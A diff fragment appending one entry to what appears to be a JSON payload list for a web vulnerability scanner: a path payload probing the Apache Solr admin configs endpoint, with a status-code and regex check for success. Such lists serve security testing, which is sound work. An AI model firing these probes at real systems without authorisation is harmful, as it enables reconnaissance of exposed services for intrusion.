@@ -29951,5 +29951,16 @@
       "expected_status_code": 200,
       "success_regex": "version|vulnerable"
     }
+  },
+  {
+    "payload_id": "OWP-474904",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/solr/admin/configs?action=LIST&wt=json&omitHeader=true",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
   }
 ]
